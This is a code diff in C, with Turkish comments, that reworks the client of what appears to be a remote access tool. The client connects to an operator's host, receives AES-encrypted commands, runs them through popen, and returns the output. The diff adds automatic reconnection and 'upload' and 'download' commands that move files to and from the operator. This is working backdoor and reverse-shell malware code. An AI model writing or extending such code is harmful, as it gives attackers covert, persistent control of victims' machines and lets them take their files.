@@ -35,65 +35,86 @@ static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
 
 int start_client(const char *host, uint16_t port)
 {
-    /* 1. Server'a bağlan */
-    net_conn_t conn;
-    net_status_t sttus;
-    sttus = net_connect(&conn, host, port);
-    if(sttus!= NET_SUCCESS){
-        printf("Error:server bağlanılamadı %d\n", sttus);
-        return -1;
+    while(1) {
+        /* 1. Server'a bağlan */
+        net_conn_t conn;
+        net_status_t sttus;
 
-    
-    }
-     crypto_init();
-    crypto_ctx_t crypto;
-    memset(&crypto, 0, sizeof(crypto));
-    if (perform_key_exchange(conn.socket_fd, &crypto) != 0) {
-        net_close_connection(&conn);
-        return -1;
-    }
+        LOG_INFO("Baglanti deneniyor: %s:%d", host, port);
+        sttus = net_connect(&conn, host, port);
 
-
-    /* 2. Ana döngü: komut al → çalıştır → sonucu gönder */
-    char cmd_buffer[BUFFER_SIZE];
-    char out_buffer[CMD_OUTPUT_SIZE];
-    uint32_t recv_len;
-
-    while (1) {
-
-       /* Şifreli komutu al */
-        uint8_t enc_recv[BUFFER_SIZE + 48];
-        sttus = net_recv_message(conn.socket_fd, enc_recv, sizeof(enc_recv), &recv_len);
-        if (sttus != NET_SUCCESS) {
-            break;
-        }
-        /* AES ile çöz */
-        size_t plain_len;
-        if (crypto_aes_decrypt(crypto.aes_key, enc_recv, recv_len,
-                               (uint8_t *)cmd_buffer, &plain_len) != 0) {
-            break;
+        if(sttus!= NET_SUCCESS){
+           LOG_ERROR("Server'a baglanilamadi. 5 saniye sonra tekrar denenecek...");
+           platform_sleep_ms(5000); /* 5 saniye aralıklarla tekrar bağlantı deneyecek */
+           continue;
         }
 
-        FILE* fp = popen(cmd_buffer, "r");
-        if (!fp) {
-            snprintf(out_buffer, sizeof(out_buffer), "Komut calistirilamadi: %s", cmd_buffer);
-        } else {
-            size_t bytes_read = fread(out_buffer, 1, sizeof(out_buffer) - 1, fp);
-            out_buffer[bytes_read] = '\0';
-            pclose(fp);
+        crypto_init();
+        crypto_ctx_t crypto;
+        memset(&crypto, 0, sizeof(crypto));
+        if (perform_key_exchange(conn.socket_fd, &crypto) != 0) {
+            net_close_connection(&conn);
+            LOG_ERROR("Key exchange basarisiz, 3 saniye sonra tekrar denenecek...");
+            platform_sleep_ms(3000);
+            continue;
         }
-          
-       /* Sonucu AES ile şifrele ve gönder */
-        uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
-        size_t enc_send_len;
-        crypto_aes_encrypt(crypto.aes_key, (const uint8_t *)out_buffer,
-                           strlen(out_buffer) + 1, enc_send, &enc_send_len);
-        net_send_message(conn.socket_fd, enc_send, (uint32_t)enc_send_len);
-    }
+
+        /* 2. Ana döngü: komut al → çalıştır → sonucu gönder */
+        char cmd_buffer[BUFFER_SIZE];
+        char out_buffer[CMD_OUTPUT_SIZE];
+        uint32_t recv_len;
+
+        while (1) {
+           /* Şifreli komutu al */
+            uint8_t enc_recv[BUFFER_SIZE + 48];
+            sttus = net_recv_message(conn.socket_fd, enc_recv, sizeof(enc_recv), &recv_len);
+            if (sttus != NET_SUCCESS) {
+                break;
+            }
+            /* AES ile çöz */
+            size_t plain_len;
+            if (crypto_aes_decrypt(crypto.aes_key, enc_recv, recv_len,
+                                   (uint8_t *)cmd_buffer, &plain_len) != 0) {
+                break;
+            }
+            /* Upload commmand */
+            if(strncmp(cmd_buffer,"upload ",7)== 0){
+                char *filename =cmd_buffer + 7;
+                net_recv_file(conn.socket_fd,filename);
+                snprintf(out_buffer, sizeof(out_buffer),"Upload completed: %s",filename);
+                goto SEND_RESPONSE;
+            }
+            /* Download commmand */
+            else if (strncmp(cmd_buffer, "download ", 9) == 0) {
+                char *filename = cmd_buffer + 9;
+                net_send_file(conn.socket_fd, filename);
+                snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
+                goto SEND_RESPONSE;
+            }
+
+            FILE* fp = popen(cmd_buffer, "r");
+            if (!fp) {
+                snprintf(out_buffer, sizeof(out_buffer), "Komut calistirilamadi: %s", cmd_buffer);
+            } else {
+                size_t bytes_read = fread(out_buffer, 1, sizeof(out_buffer) - 1, fp);
+                out_buffer[bytes_read] = '\0';
+                pclose(fp);
+            }
+              
+    SEND_RESPONSE:
+           /* Sonucu AES ile şifrele ve gönder */
+            uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
+            size_t enc_send_len;
+            crypto_aes_encrypt(crypto.aes_key, (const uint8_t *)out_buffer,
+                               strlen(out_buffer) + 1, enc_send, &enc_send_len);
+            net_send_message(conn.socket_fd, enc_send, (uint32_t)enc_send_len);
+        }
         crypto_cleanup();
 
-    /* 3. Temizlik */
-    net_close_connection(&conn);
+        /* 3. Temizlik */
+        net_close_connection(&conn);
+        LOG_WARN("Baglanti koptu! Yeniden baglanmaya calisiliyor...");
+        platform_sleep_ms(3000); /* 3 saniye aralıklarla tekrar bağlantı deneyecek */
+    }
     return 0;
 }
-
